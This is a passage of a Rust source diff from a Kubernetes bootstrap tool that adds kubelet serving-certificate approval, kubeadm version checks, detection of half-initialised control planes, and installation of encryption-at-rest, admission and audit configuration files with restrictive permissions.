+/// Decides which kubelet serving CSRs to approve: pure, so the decision can be
+/// tested without a cluster.
+///
+/// `kubeletConfiguration.serverTLSBootstrap` makes every kubelet ask the
+/// cluster for a serving certificate instead of self-signing one, and the
+/// kube-controller-manager's built-in approver deliberately does NOT approve
+/// those: «the CSR approving controllers implemented in core Kubernetes do not
+/// approve node serving certificates», for the sound reason that a node that
+/// can ask for any name could ask for another node's. Somebody has to decide,
+/// and here the somebody is the apply that just built the cluster.
+///
+/// Three conditions, all required:
+///
+/// 1. the signer is `kubernetes.io/kubelet-serving` — a client-certificate CSR
+///    (`kubernetes.io/kube-apiserver-client-kubelet`) is a different thing with
+///    a different blast radius and is never touched here;
+/// 2. the requesting identity is `system:node:<X>` where `X` is a node THIS
+///    CLUSTER has registered, taken from `kubectl get nodes` rather than from
+///    the manifest — a manifest host may be named by IP while the node
+///    registers under its hostname, so matching labels would silently approve
+///    nothing on exactly the clusters that need it most;
+/// 3. the CSR is still pending, i.e. carries no condition. Re-approving is not
+///    harmful but a second `apply` reporting that it approved certificates it
+///    did not is the kind of small dishonesty this repo audits itself for.
+///
+/// # What this does NOT check, and why that is stated rather than hidden
+///
+/// It does not parse `spec.request` to verify that the SANs inside the CSR
+/// name that node and no other. A production approver controller does; doing
+/// it here means an ASN.1 parse of a PEM blob, which is a dependency and a
+/// decoder this binary does not have. So the guarantee is «the requester holds
+/// the client credentials of a node this cluster registered», not «the
+/// certificate it asked for describes that node». That is materially stronger
+/// than blanket approval and materially weaker than a real approver, and an
+/// operator who needs the stronger property should run one and leave this
+/// alone.
+///
+/// This engine does hold the stronger line where it can: `node_enroll`'s own
+/// CA ignores what a CSR claims and issues for the TOKEN's identity («the
+/// subject is the token's identity, whatever the CSR claims»). That doctrine
+/// is unavailable here for a structural reason, not a lazy one — the signer is
+/// the kube-controller-manager and this engine is only an approver, so it can
+/// say yes or no to a request and cannot rewrite its subject.
+pub(crate) fn csrs_to_approve(csr_listing: &str, node_names: &[String]) -> Vec<String> {
+    csr_listing
+        .lines()
+        .filter_map(|line| {
+            let mut cols = line.split('\t');
+            let name = cols.next()?.trim();
+            let signer = cols.next()?.trim();
+            let username = cols.next()?.trim();
+            // Absent when the CSR is pending: `{.status.conditions[*].type}`
+            // renders nothing at all, so the column may be missing entirely
+            // rather than empty.
+            let conditions = cols.next().unwrap_or("").trim();
+            if name.is_empty() || signer != KUBELET_SERVING_SIGNER || !conditions.is_empty() {
+                return None;
+            }
+            // `strip_prefix` and then an EXACT match against the node list:
+            // `starts_with("system:node:")` plus a `contains` of the node name
+            // would accept `system:node:evil-cp1` for a cluster holding `cp1`.
+            let node = username.strip_prefix("system:node:")?;
+            node_names
+                .iter()
+                .any(|n| n == node)
+                .then(|| name.to_string())
+        })
+        .collect()
+}
+
+/// Approves the kubelet serving CSRs of the nodes this cluster registered —
+/// the second half of `serverTLSBootstrap: true`.
+///
+/// NOT fatal when it fails. The cluster is up by the time this runs and its
+/// certificates are a hardening step, so a failure here must not make a
+/// successful bootstrap report failure. It is a LOUD warning instead, naming
+/// the command, because an unapproved CSR leaves that kubelet with no serving
+/// certificate at all and `kubectl logs`/`exec` against it stop working: the
+/// operator has to know, even though the apply succeeded.
+fn approve_kubelet_serving_csrs(cp1: &SshTarget, node_names: &[String]) -> Result<usize> {
+    const KUBECTL: &str = "kubectl --kubeconfig=/etc/kubernetes/admin.conf";
+    let listing = remote::ssh_run(
+        cp1,
+        &format!("{KUBECTL} get csr -o jsonpath='{{range .items[*]}}{CSR_COLUMNS}{{\"\\n\"}}{{end}}' 2>/dev/null"),
+    )?;
+    let names = csrs_to_approve(&listing, node_names);
+    if names.is_empty() {
+        return Ok(0);
+    }
+    // One call for all of them: `kubectl certificate approve` takes several
+    // names, and N round-trips over ssh for N nodes is N times the latency for
+    // no gain.
+    remote::ssh_run(
+        cp1,
+        &format!("{KUBECTL} certificate approve {}", names.join(" ")),
+    )?;
+    Ok(names.len())
+}
+
 /// otherwise succeeded). `Err` only when NOT EVEN ONE node reached `Ready`
 /// by the deadline: `kubeadm join` succeeding on every host and zero of
 /// them ever going `Ready` is the exact signature of a CNI that was never
@@ -3040,9 +3746,16 @@ fn wait_for_cluster_ready(
             "kubectl --kubeconfig=/etc/kubernetes/admin.conf get nodes --no-headers 2>/dev/null",
         )
         .unwrap_or_default();
+        // Asked of the STATUS column's PARTS: a cordoned node prints
+        // `Ready,SchedulingDisabled` and used to be counted as NOT Ready
+        // here, which at 0 of N made this function return the error below —
+        // «has no working pod network» — about a cluster whose network was
+        // fine and whose nodes were merely mid-`drain`. One predicate, shared
+        // with `net_profiles_install::parse_readiness`, which asks the same
+        // question on the other wait path. See `node_line_is_ready`.
         let ready = out
             .lines()
-            .filter(|l| l.split_whitespace().nth(1) == Some("Ready"))
+            .filter(|l| net_profiles_install::node_line_is_ready(l))
             .count();
         if ready >= expected && expected > 0 {
             return Ok(true);
@@ -4220,9 +4933,24 @@ pub(crate) struct HostPrep<'a> {
     pub profile: &'a str,
     /// The preflight to push when the node's golden predates it.
     pub preflight_script: Option<&'a std::path::Path>,
+    /// `control-plane` or `worker` — which set of ports the preflight checks.
+    ///
+    /// The first thing in this struct that distinguishes the two roles:
+    /// everything above is identical on every host and was written that way on
+    /// purpose. The ports are not, because the sets differ (6443, 2379-2380,
+    /// 10257 and 10259 exist only on a control plane), and asking a worker for
+    /// a control plane's ports would refuse a node for a port nothing on it
+    /// will ever bind.
+    pub role: &'static str,
 }
 
-fn prepare_host(target: &SshTarget, label: &str, prep: &HostPrep) -> Result<()> {
+/// The two values [`HostPrep::role`] takes. Constants and not literals at the
+/// call sites: the node preflight exits 2 on any other word, so a typo here
+/// would be «uso incorrecto» on every host rather than a compile error.
+pub(crate) const ROLE_CONTROL_PLANE: &str = "control-plane";
+pub(crate) const ROLE_WORKER: &str = "worker";
+
+fn prepare_host(target: &SshTarget, label: &str, prep: &HostPrep) -> Result<NodeIdentity> {
     // Same single resolution the image build uses: a manifest with no
     // `spec.k8sVersion` used to configure a `stable:/v1.31` apt repo on hosts
     // that `resolve_vm_image` had meanwhile defaulted to the 1.36 golden.
@@ -4235,10 +4963,35 @@ fn prepare_host(target: &SshTarget, label: &str, prep: &HostPrep) -> Result<()> 
             .map_err(|e| Error::Invalid(format!("[{label}] {}: {e}", r.name)))?;
     }
 
+    // AFTER the recipes, and on EVERY host rather than only on the one that
+    // runs `kubeadm init`: a worker carrying the wrong kubeadm minor is as
+    // broken as a control-plane, it just fails later and further away. The
+    // recipes above have had their chance to install what was asked for; what
+    // reaches here is what the node will really bootstrap with.
+    check_requested_version_installed(
+        label,
+        prep.k8s_version,
+        remote_kubeadm_version(target).as_deref(),
+    )?;
+
     install_cri(target, label, prep.cri_bin, prep.cri_service)?;
     install_cli(target, label, prep.cli_bin)?;
-    run_node_preflight(target, label, prep.profile, prep.preflight_script)?;
-    Ok(())
+    run_node_preflight(
+        target,
+        label,
+        prep.profile,
+        prep.role,
+        prep.preflight_script,
+    )?;
+    // Read here rather than parsed out of the preflight's output, and the
+    // reason is the one case that matters. `run_node_preflight` pushes the
+    // script only when the node does not HAVE it — a golden that carries an
+    // older copy keeps it — so the nodes whose identity is most likely to
+    // collide, the ones cloned from an old image, are exactly the nodes whose
+    // preflight would print no identity lines at all. The refusal cannot
+    // depend on the version of a script that lives on the machine being
+    // judged.
+    Ok(read_node_identity(target))
 }
 
 /// Where the golden image installs the node preflight, and where
@@ -4268,6 +5021,7 @@ fn run_node_preflight(
     target: &SshTarget,
     label: &str,
     profile: &str,
+    role: &str,
     script: Option<&std::path::Path>,
 ) -> Result<()> {
     if !remote::ssh_check(target, &format!("test -x {REMOTE_NODE_PREFLIGHT}")) {
@@ -4293,7 +5047,11 @@ fn run_node_preflight(
         })
         .map_err(|e| Error::Invalid(format!("[{label}] node preflight: {e}")))?;
     }
-    let out = remote::ssh_run(target, &format!("{REMOTE_NODE_PREFLIGHT} {profile}"));
+    // The role is a SECOND argument, and the script treats it as optional: a
+    // node still carrying a preflight from an older release ignores it and
+    // skips the port checks, rather than exiting 2 for «uso incorrecto» and
+    // failing every host on an argument this release added.
+    let out = remote::ssh_run(target, &format!("{REMOTE_NODE_PREFLIGHT} {profile} {role}"));
     match out {
         Ok(_) => Ok(()),
         // The script prints one line per check and exits non-zero naming what
@@ -4360,13 +5118,100 @@ fn run_node_preflight(
 /// `DEFAULT_K8S_VERSION` carries a patch, that is a node asking for images it
 /// does not have. So the two consumers deliberately read different things: the
 /// repo path the resolved version, this one `spec.k8sVersion` as written.
-pub(crate) fn kubeadm_version_arg(spec_version: Option<&str>) -> Option<String> {
+pub(crate) fn kubeadm_version_arg(
+    spec_version: Option<&str>,
+    installed: Option<&str>,
+) -> Option<String> {
     let v = spec_version?;
     // Three dot-separated numeric components = a full semver kubeadm accepts.
+    // The operator pinned a patch; it travels through untouched.
     if v.split('.').count() >= 3 && v.split('.').all(|c| !c.is_empty()) {
         return Some(format!("v{v}"));
     }
-    None
+    // Major.minor — the shape every shipped example uses, and the one kubeadm
+    // refuses («"v1.34" doesn't match patterns for neither semantic version
+    // nor labels»). This used to return `None` here, which is what made
+    // `spec.k8sVersion` reach kubeadm as NOTHING: the cluster came up at
+    // whatever version the golden image had, with no line saying so.
+    //
+    // The patch is taken from the NODE, never invented. That is the same
+    // reasoning that refused to fake `.0`: on the golden this was first
+    // measured, kubeadm is 1.34.12 and `preseed_k8s_images` cached v1.34.12
+    // images, so `v1.34.0` would make kubeadm want images the node does not
+    // have. `v1.34.12` is both a version kubeadm accepts and the one whose
+    // images are already there.
+    //
+    // Only when the node's minor AGREES. A node that disagrees is refused by
+    // `check_requested_version_installed` before this is ever read, and
+    // falling back to `None` here keeps the old behaviour for the case where
+    // the version could not be read at all — kubeadm then uses its own, which
+    // is a defensible default, unlike a number this function made up.
+    let installed = installed?;
+    (k8s_recipes::major_minor(installed) == k8s_recipes::major_minor(v))
+        .then(|| format!("v{installed}"))
+}
+
+/// The version of `kubeadm` actually installed on a node, without the leading
+/// `v` (`"1.37.1"`). `None` when it could not be read — treated as "unknown"
+/// by every caller, never as agreement.
+fn remote_kubeadm_version(target: &SshTarget) -> Option<String> {
+    let out = remote::ssh_run(target, "kubeadm version -o short 2>/dev/null").ok()?;
+    let v = out.trim().trim_start_matches('v').to_string();
+    // Must look like a version: the alternative is passing a stray line of
+    // stderr into `--kubernetes-version=`.
+    let ok = v.split('.').count() >= 2
+        && v.split('.')
+            .all(|c| !c.is_empty() && c.chars().all(|ch| ch.is_ascii_digit()));
+    ok.then_some(v)
+}
+
+/// Does the kubeadm on this node satisfy what the manifest asked for?
+///
+/// **PURE**, so the rule is tested without a host. Compared at MINOR level:
+/// the apt repo only exists at minor granularity, so a patch is whatever that
+/// repo publishes today and pinning one is the operator's business, not a
+/// mismatch.
+///
+/// This is the honest half of the `spec.k8sVersion` fix. The recipes now
+/// install the requested minor; this refuses the cases they cannot fix — a
+/// held package, a repo the node cannot reach, an air-gapped golden. Before
+/// both, the request was dropped in silence and the only way to find out was
+/// to read `kubectl version` on a cluster that was already built.
+fn check_requested_version_installed(
+    label: &str,
+    requested: Option<&str>,
+    installed: Option<&str>,
+) -> Result<()> {
+    let Some(req) = requested else {
+        // Nothing was asked for: whatever the node has is the answer, which is
+        // what `kubeadm_version_arg(None, _)` also says.
+        return Ok(());
+    };
+    let Some(got) = installed else {
+        return Err(Error::Invalid(super::po::tf(
+            "[{label}] the manifest asks for Kubernetes {req} but `kubeadm version` could not be \
+             read on this host, so there is no way to tell what it would bootstrap — fix the \
+             node (is `kubeadm` installed and on PATH?) rather than letting the version be \
+             whatever the image happened to carry",
+            &[("label", label), ("req", req)],
+        )));
+    };
+    if k8s_recipes::major_minor(got) == k8s_recipes::major_minor(req) {
+        return Ok(());
+    }
+    Err(Error::Invalid(super::po::tf(
+        "[{label}] the manifest asks for Kubernetes {req} and this host has kubeadm {got} — \
+         refusing, because the cluster would be built at {got} with nothing saying so. The \
+         packages are `apt-mark hold`-ed by design, so this is usually a golden image built for \
+         another version: either rebuild it with `delonix vm image build --k8s-version {req}`, or \
+         set `spec.k8sVersion: \"{gotmm}\"` to ask for what the image actually carries",
+        &[
+            ("label", label),
+            ("req", req),
+            ("got", got),
+            ("gotmm", k8s_recipes::major_minor(got)),
+        ],
+    )))
 }
 
 /// Remote path the `delonix` CLI lives at (the golden image's own convention —
@@ -4728,8 +5573,15 @@ impl JoinInfo {
 /// The file a previous `kubeadm init` leaves, and the check that says the
 /// control plane it built is actually up.
 const KUBEADM_INIT_MARKER: &str = "/etc/kubernetes/admin.conf";
-const KUBEADM_INIT_HEALTH: &str =
-    "kubectl --kubeconfig /etc/kubernetes/admin.conf get --raw=/readyz --request-timeout=10s";
+/// `/readyz` and not `/healthz`: ready to SERVE is the property a join needs,
+/// and the one `recover_join_info` is about to rely on when it asks the API
+/// server for a token. The body is compared, not just the exit status: a
+/// `kubectl` that cannot reach the API server also exits non-zero, and the
+/// bounded `--request-timeout` is what keeps a dead API server from turning
+/// one probe into a hang.
+const KUBEADM_INIT_HEALTH: &str = "kubectl --kubeconfig=/etc/kubernetes/admin.conf \
+                                   get --raw=/readyz --request-timeout=10s 2>/dev/null \
+                                   | grep -qx ok";
 /// The same pair for a previous `kubeadm join`.
 const KUBEADM_JOIN_MARKER: &str = "/etc/kubernetes/kubelet.conf";
 const KUBEADM_JOIN_HEALTH: &str = "systemctl is-active --quiet kubelet";
@@ -4784,6 +5636,335 @@ fn prior_kubeadm(target: &SshTarget, marker: &str, health: &str) -> PriorKubeadm
     )
 }
 
+/// What a host's control plane actually IS, as opposed to what the presence
+/// of one file suggests.
+///
+/// **BUG FOUND (2026-12-05).** `kubeadm_init` decided "this node is already
+/// initialised" from `test -f /etc/kubernetes/admin.conf`. That file is
+/// written by kubeadm's `kubeconfig` phase, which runs BEFORE
+/// `wait-control-plane`, `upload-certs` and `addon/*` — so an init that died
+/// at `wait-control-plane` (the exact failure `dist/delonix-cri.service`
+/// records from 2026-08-16, four static pods killed at once by the service
+/// cgroup) left the file behind, and the NEXT `cluster apply` went straight to
+/// `recover_join_info` on a cluster that had never come up. Three states,
+/// three different right answers, were being read as two.
+///
+/// Kubernetes is unambiguous about the remedy and it is not "try again":
+/// «To run `kubeadm init` again, you must first tear down the cluster», with
+/// `kubeadm reset` plus the iptables/IPVS, `/etc/cni/net.d` and `$HOME/.kube`
+/// cleanup that reset explicitly does not do. That is `cluster reset`
+/// ([`cmd_reset`]), which is the other half of this fix: naming a dirty state
+/// is only useful if there is a command that resolves it.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum ControlPlaneState {
+    /// No `admin.conf`: nothing has run here. `kubeadm init` is correct.
+    Fresh,
+    /// `admin.conf` AND an API server that answers `/readyz`. Already
+    /// initialised; recover the join material and carry on.
+    Ready,
+    /// `admin.conf` present and the API server never answered. Refused by
+    /// name — see [`ControlPlaneState::Dirty`]'s only call site.
+    Dirty,
+}
+
+/// Probes a host for [`ControlPlaneState`], waiting up to `settle` for an API
+/// server that may still be starting.
+///
+/// The wait is what keeps this from turning a slow boot into a false `Dirty`:
+/// a control plane that comes back after a reboot takes tens of seconds to
+/// answer, and `cluster apply` is exactly the command someone re-runs then.
+/// A bounded wait distinguishes "still coming up" from "never came up"; no
+/// wait at all would only have moved the dishonesty somewhere else.
+fn control_plane_state(cp1: &SshTarget, settle: Duration) -> ControlPlaneState {
+    // The probe, the retry and the three answers are `classify_prior_kubeadm`'s
+    // — the same PURE classifier the join path uses, so there is one mechanism
+    // in this file and not two that could drift apart. This wrapper does the
+    // two things that are specific to the control plane: it turns `settle` (a
+    // duration, which is what the caller of `cluster apply` reasons in) into
+    // the attempts/pause pair, and it renames the three answers for a reader
+    // who is looking at an API server rather than at a kubelet.
+    const PAUSE: Duration = Duration::from_secs(5);
+    let attempts = u32::try_from(settle.as_secs() / PAUSE.as_secs())
+        .unwrap_or(u32::MAX)
+        .max(1);
+    classify_prior_kubeadm(
+        remote::ssh_check(cp1, &format!("test -f {KUBEADM_INIT_MARKER}")),
+        || remote::ssh_check(cp1, KUBEADM_INIT_HEALTH),
+        attempts,
+        PAUSE,
+    )
+    .into()
+}
+
+/// The three answers, renamed for a reader looking at an API server. Written
+/// as a conversion and not inlined above so that it can be ASSERTED: which of
+/// the three a probe result maps onto is the whole of the 2026-12-05 bug —
+/// `Healthy` reading as `Dirty` would refuse every healthy cluster, and
+/// `Broken` reading as `Ready` would restore the bug this closed, building a
+/// cluster on a control plane that never came up. Neither is visible from a
+/// type check.
+impl From<PriorKubeadm> for ControlPlaneState {
+    fn from(prior: PriorKubeadm) -> Self {
+        match prior {
+            PriorKubeadm::Fresh => ControlPlaneState::Fresh,
+            PriorKubeadm::Healthy => ControlPlaneState::Ready,
+            PriorKubeadm::Broken => ControlPlaneState::Dirty,
+        }
+    }
+}
+
+/// Is the API server on this host ALREADY reading the files we just installed?
+///
+/// Asked because of a dishonesty this phase would otherwise ship. The three
+/// files are named by `apiServer.extraArgs`, and those args reach the API
+/// server through the static pod manifest that `kubeadm init` GENERATES. On a
+/// cluster that is already up, this apply installs the files and changes
+/// nothing else: the manifest was written before these flags existed, so the
+/// Secrets stay in plaintext, the namespaces stay `privileged`, and nothing is
+/// audited — while the step above would have printed «a new secretbox key,
+/// installed» and read as a cluster that had just been hardened.
+///
+/// Three answers, not two, and the middle one is the point:
+/// * no manifest at all — nothing has been initialised here, so the flags
+///   arrive with the init that follows. Nothing to say.
+/// * a manifest that names the encryption config — in force. Nothing to say.
+/// * a manifest that does NOT name it — the files are on disk and inert, and
+///   the operator has to be told, because no other symptom will tell them.
+fn apiserver_reads_the_security_files(cp1: &SshTarget) -> Option<bool> {
+    const MANIFEST: &str = "/etc/kubernetes/manifests/kube-apiserver.yaml";
+    if !remote::ssh_check(cp1, &format!("test -f {MANIFEST}")) {
+        return None;
+    }
+    Some(remote::ssh_check(
+        cp1,
+        &format!("grep -q -- --encryption-provider-config= {MANIFEST}"),
+    ))
+}
+
+/// secretbox wants a 32-byte key. Not a parameter: a shorter one is rejected
+/// by the API server at startup, which is a crash-looping control plane.
+const ENCRYPTION_KEY_BYTES: usize = 32;
+
+/// The key's name inside the `EncryptionConfiguration`. Numbered because the
+/// documented rotation procedure works by ADDING a key — `delonix-key-2` first
+/// in the list, `delonix-key-1` kept second until every Secret has been
+/// rewritten — so the name has to leave room for a successor.
+const ENCRYPTION_KEY_NAME: &str = "delonix-key-1";
+
+/// The three files every control-plane host must hold BEFORE `kubeadm init`,
+/// and before any `kubeadm join --control-plane`.
+///
+/// They are rendered ONCE, here, and installed byte-identically on every
+/// control plane. For the admission config and the audit policy that is merely
+/// tidy. For the encryption config it is the correctness property of the whole
+/// feature: every API server reads and writes the SAME etcd, so two control
+/// planes with different keys give a cluster where a Secret written through
+/// one API server cannot be read through the other — intermittently, depending
+/// on which one the load balancer picked, which is the worst possible shape
+/// for the bug to take.
+struct ControlPlaneSecurityFiles {
+    encryption_config: String,
+    admission_config: String,
+    audit_policy: String,
+    /// True when the encryption config came off cp1 instead of being made
+    /// here. Reported to the operator, because «reused» and «generated» are
+    /// the difference between a re-apply that kept the cluster's Secrets
+    /// readable and one that did not.
+    encryption_key_reused: bool,
+}
+
+/// 32 bytes from `/dev/urandom`, standard base64.
+///
+/// `/dev/urandom` directly and no `rand`/`getrandom` crate, which is this
+/// repo's existing precedent for key material (`scaffold::random_key_32`,
+/// `node_enroll`). No fallback: a key that is not random is worse than a
+/// failed apply, because the failed apply is visible.
+fn new_encryption_key() -> Result<String> {
+    use base64::Engine;
+    use std::io::Read;
+    let mut bytes = [0u8; ENCRYPTION_KEY_BYTES];
+    std::fs::File::open("/dev/urandom")
+        .and_then(|mut f| f.read_exact(&mut bytes))
+        .map_err(|e| {
+            Error::Invalid(format!(
+                "{}: {e}",
+                super::po::t("reading /dev/urandom for the encryption key")
+            ))
+        })?;
+    Ok(base64::engine::general_purpose::STANDARD.encode(bytes))
+}
+
+/// Does this text hold a usable `EncryptionConfiguration` — one with an actual
+/// key in it?
+///
+/// Parsed, not grepped. `contains("EncryptionConfiguration")` is satisfied by
+/// the word appearing in a comment, in a half-written file, or in a document
+/// whose `keys` list is empty; and the decision this answers is whether to
+/// KEEP the file or generate a new key, where a wrong «keep» is a control
+/// plane that will not start and a wrong «generate» makes every Secret already
+/// in etcd undecipherable. So the check walks to the key and requires it to be
+/// there and non-empty.
+pub(crate) fn holds_an_encryption_key(text: &str) -> bool {
+    let Ok(doc) = serde_yaml::from_str::<serde_yaml::Value>(text) else {
+        return false;
+    };
+    if doc.get("kind").and_then(|k| k.as_str()) != Some("EncryptionConfiguration") {
+        return false;
+    }
+    let Some(resources) = doc.get("resources").and_then(|r| r.as_sequence()) else {
+        return false;
+    };
+    resources.iter().any(|entry| {
+        entry
+            .get("providers")
+            .and_then(|p| p.as_sequence())
+            .is_some_and(|providers| {
+                providers.iter().any(|provider| {
+                    provider
+                        .get("secretbox")
+                        .and_then(|sb| sb.get("keys"))
+                        .and_then(|k| k.as_sequence())
+                        .is_some_and(|keys| {
+                            keys.iter().any(|key| {
+                                key.get("secret")
+                                    .and_then(|s| s.as_str())
+                                    .is_some_and(|s| !s.trim().is_empty())
+                            })
+                        })
+                })
+            })
+    })
+}
+
+/// cp1's existing encryption config, or `None` to mean «make a new key».
+///
+/// cp1 is the source of truth and not a local state file, which is the same
+/// doctrine the rest of this engine's idempotency runs on: the HOST is the
+/// state. It also happens to be the only answer that is right — a key cached
+/// on the operator's laptop is a key the next operator does not have, and a
+/// key regenerated because the laptop changed is every Secret in the cluster
+/// lost.
+///
+/// Every failure reads as `None` deliberately EXCEPT one: an unreadable or
+/// malformed file on a host that already has a cluster. That case is caught by
+/// the caller, which only generates when the control plane is not yet
+/// initialised.
+fn remote_encryption_config(cp1: &SshTarget) -> Option<String> {
+    let path = kubeadm_config::ENCRYPTION_CONFIG_PATH;
+    if !remote::ssh_check(cp1, &format!("test -s {path}")) {
+        return None;
+    }
+    // stdout ONLY, and never logged or included in an error: this file IS the
+    // key. Same reasoning as `fetch_kubeconfig`'s `cat admin.conf`.
+    let text = remote::ssh_run_stdout(cp1, &format!("cat {path}")).ok()?;
+    holds_an_encryption_key(&text).then_some(text)
+}
+
+/// Renders the three files, reusing cp1's encryption key when it has one.
+fn control_plane_security_files(cp1: &SshTarget) -> Result<ControlPlaneSecurityFiles> {
+    let existing = remote_encryption_config(cp1);
+    let encryption_key_reused = existing.is_some();
+    let encryption_config = match existing {
+        Some(text) => text,
+        None => {
+            kubeadm_config::render_encryption_config(ENCRYPTION_KEY_NAME, &new_encryption_key()?)?
+        }
+    };
+    Ok(ControlPlaneSecurityFiles {
+        encryption_config,
+        admission_config: kubeadm_config::render_admission_config()?,
+        audit_policy: kubeadm_config::render_audit_policy()?,
+        encryption_key_reused,
+    })
+}
+
+/// The remote install script. Pure and separate so the modes are a unit test
+/// and not a thing to read carefully: the encryption config at 0600 in a 0700
+/// directory is the difference between a key only root can read and a key any
+/// local user on the node can read, and `install -d` is what makes that true
+/// on a directory that ALREADY exists (plain `mkdir -p` leaves an existing
+/// directory's mode alone).
+///
+/// `&&`-chained, never `set -e`: this string is run inside
+/// `staged_install_script`'s `{ ... }; rc=$?; rm -rf {dir}` wrapper, and
+/// `set -e` would exit the shell on the first failure WITHOUT reaching the
+/// cleanup. It must also not end in `|| true`, which is how a failed
+/// `kubeadm reset` once reported a clean host (B9's sibling defect).
+fn security_files_install_script(dir: &str) -> String {
+    format!(
+        "install -d -m 0700 {enc_dir} && \
+         install -d -m 0755 {adm_dir} {pol_dir} && \
+         install -d -m 0700 {log_dir} && \
+         install -m 0600 {dir}/encryption-config.yaml {enc} && \
+         install -m 0644 {dir}/admission-control.yaml {adm} && \
+         install -m 0644 {dir}/audit-policy.yaml {pol}",
+        enc_dir = kubeadm_config::ENCRYPTION_CONFIG_DIR,
+        adm_dir = kubeadm_config::ADMISSION_CONFIG_DIR,
+        pol_dir = kubeadm_config::AUDIT_POLICY_DIR,
+        log_dir = kubeadm_config::AUDIT_LOG_DIR,
+        enc = kubeadm_config::ENCRYPTION_CONFIG_PATH,
+        adm = kubeadm_config::ADMISSION_CONFIG_PATH,
+        pol = kubeadm_config::AUDIT_POLICY_PATH,
+    )
+}
+
+/// Puts the three files on one control-plane host.
+fn install_control_plane_security_files(
+    target: &SshTarget,
+    label: &str,
+    files: &ControlPlaneSecurityFiles,
+) -> Result<()> {
+    // `write_private_temp` for all three, not just the key: the admission
+    // config and the audit policy are not secret, but the local staging path
+    // being this operation's own rather than a guessable `/tmp` name is what
+    // stops another local user pre-planting a symlink and having the scp
+    // write somewhere else. Same defence as the kubeadm config's.
+    let local: Vec<(String, &str)> = vec![
+        (
+            files.encryption_config.clone(),
+            "delonix-encryption-config.yaml",
+        ),
+        (
+            files.admission_config.clone(),
+            "delonix-admission-control.yaml",
+        ),
+        (files.audit_policy.clone(), "delonix-audit-policy.yaml"),
+    ];
+    let mut temps: Vec<PathBuf> = Vec::new();
+    for (text, name) in &local {
+        match delonix_state::write_private_temp(name, text.as_bytes()) {
+            Ok(p) => temps.push(p),
+            Err(e) => {
+                for t in &temps {
+                    let _ = std::fs::remove_file(t);
+                }
+                return Err(Error::Invalid(format!(
+                    "[{label}] {}: {e}",
+                    super::po::t("writing the control-plane security files locally")
+                )));
+            }
+        }
+    }
+    let outcome = stage_files_and_install(
+        target,
+        &[
+            (temps[0].as_path(), "encryption-config.yaml"),
+            (temps[1].as_path(), "admission-control.yaml"),
+            (temps[2].as_path(), "audit-policy.yaml"),
+        ],
+        security_files_install_script,
+    );
+    for t in &temps {
+        let _ = std::fs::remove_file(t);
+    }
+    outcome.map(|_| ()).map_err(|e| {
+        Error::Invalid(format!(
+            "[{label}] {}: {e}",
+            super::po::t("installing the control-plane security files")
+        ))
+    })
+}
+
 fn kubeadm_init(
     cp1: &SshTarget,
     label: &str,
@@ -4791,22 +5972,35 @@ fn kubeadm_init(
     spec: &ClusterSpec,
     etcd_endpoints: &[String],
 ) -> Result<JoinInfo> {
-    match prior_kubeadm(cp1, KUBEADM_INIT_MARKER, KUBEADM_INIT_HEALTH) {
-        PriorKubeadm::Fresh => {}
-        PriorKubeadm::Healthy => return recover_join_info(cp1),
-        PriorKubeadm::Broken => {
+    match control_plane_state(cp1, Duration::from_secs(60)) {
+        ControlPlaneState::Ready => return recover_join_info(cp1),
+        ControlPlaneState::Dirty => {
             return Err(Error::Invalid(super::po::tf(
-                "[{label}] a kubeadm init already ran on {host} but its API server does not answer — refusing to build on it. Reset that node (`sudo kubeadm reset -f` on {host}, which deletes its etcd data) and apply again",
-                &[("label", label), ("host", &cp1.host)],
-            )))
+                "[{label}] this host has /etc/kubernetes/admin.conf but its API server never \
+                 answered /readyz — a `kubeadm init` that died partway (the file is written \
+                 before the control plane is up), not a cluster this run can continue. \
+                 Kubernetes requires a teardown before `kubeadm init` can run again: \
+                 `delonix cluster reset -f <manifest>` (add `{label}` to reset only this \
+                 host), then re-run this apply. Look first with `journalctl -u kubelet` and \
+                 `systemctl status delonix-cri` on the host — resetting discards the evidence",
+                &[("label", label)],
+            )));
         }
+        ControlPlaneState::Fresh => {}
     }
-    // Two things need kubeadm's `--config` YAML, because flat flags cannot
-    // express either: external etcd (`ClusterConfiguration.etcd.external`)
-    // and a kube-proxy that is not the default — `addon/kube-proxy` skipped
-    // when the pod network replaces it, or a `KubeProxyConfiguration` for
-    // `ipvs`. The `stacked` + `iptables` path below is byte-for-byte
-    // unchanged, which is what keeps the default free of regression risk.
+    // EVERY cluster is initialised from a rendered `--config` now; there is no
+    // flat-flag branch below any more. The five flags it replaced map
+    // one-for-one onto fields (see `kubeadm_config`'s module header), and
+    // `--upload-certs` stays a flag because it asks for an action, not for a
+    // property of the cluster.
+    //
+    // Why the default path gave up its flags: a `KubeletConfiguration`, a Pod
+    // Security `AdmissionConfiguration`, encryption at rest and an audit
+    // policy are all kubeadm CONFIGURATION and none of them is expressible as
+    // a flag. Keeping a flag path for the default cluster would have meant
+    // every one of those features being either written twice or — the failure
+    // this actually produces — written once and silently missing from
+    // whichever path the operator was on.
     //
     // The kube-proxy mode is taken from the resolved PLAN, never from the raw
     // spec field: the plan is where "the operator did not choose" became a
@@ -4822,7 +6016,12 @@ fn kubeadm_init(
     // The SAME resolution as the flat-flag path below, for the same reason:
     // `ClusterConfiguration.kubernetesVersion` is validated by kubeadm with
     // the identical semver rule that refused `v1.34` on the command line.
-    let kubeadm_version = kubeadm_version_arg(spec.k8s_version.as_deref());
+    // Read ONCE, used by both the `--config` path below and the flat-flag
+    // path further down, so the two cannot resolve the same request
+    // differently — the exact divergence `kubeadm_config`'s own doc-comment
+    // records having shipped.
+    let installed = remote_kubeadm_version(cp1);
+    let kubeadm_version = kubeadm_version_arg(spec.k8s_version.as_deref(), installed.as_deref());
     let init_cfg = kubeadm_config::InitConfig {
         k8s_version: kubeadm_version.as_deref(),
         control_plane_endpoint: endpoint,
@@ -4832,44 +6031,30 @@ fn kubeadm_init(
         etcd_endpoints,
         kube_proxy,
     };
-    if kubeadm_config::needed(&init_cfg) {
-        let yaml = kubeadm_config::render_init_config(&init_cfg)?;
-        // `write_private_temp`, not `fs::write` to a pid-derived name: `/tmp` is
-        // world-writable and the name was guessable, so another local user could
-        // pre-plant a symlink there and redirect the write, or simply read the
-        // cluster's init configuration while it sat at the ambient umask.
-        let tmp = delonix_state::write_private_temp("delonix-kubeadm-config.yaml", yaml.as_bytes())
-            .map_err(|e| {
-                Error::Invalid(format!(
-                    "{}: {e}",
-                    super::po::t("writing local kubeadm-config.yaml")
-                ))
-            })?;
-        // Same reasoning as the local `write_private_temp` right above, applied
